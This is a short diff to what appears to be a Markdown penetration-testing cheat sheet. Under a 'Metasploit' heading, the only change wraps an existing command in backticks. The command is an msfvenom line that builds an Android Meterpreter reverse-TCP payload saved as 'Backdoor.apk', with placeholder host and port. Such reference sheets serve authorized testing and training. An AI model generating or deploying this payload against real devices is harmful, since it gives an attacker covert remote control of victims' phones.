@@ -1414,7 +1414,7 @@ Metasploit:
 
 **Create reverse shell APK**
 
-msfvenom -p android/meterpreter/reverse_tcp --platform android -a dalvik LHOST=[IP] LPORT=[PORT] R > Desktop/Backdoor.apk
+`msfvenom -p android/meterpreter/reverse_tcp --platform android -a dalvik LHOST=[IP] LPORT=[PORT] R > Desktop/Backdoor.apk`
 
 ***
 
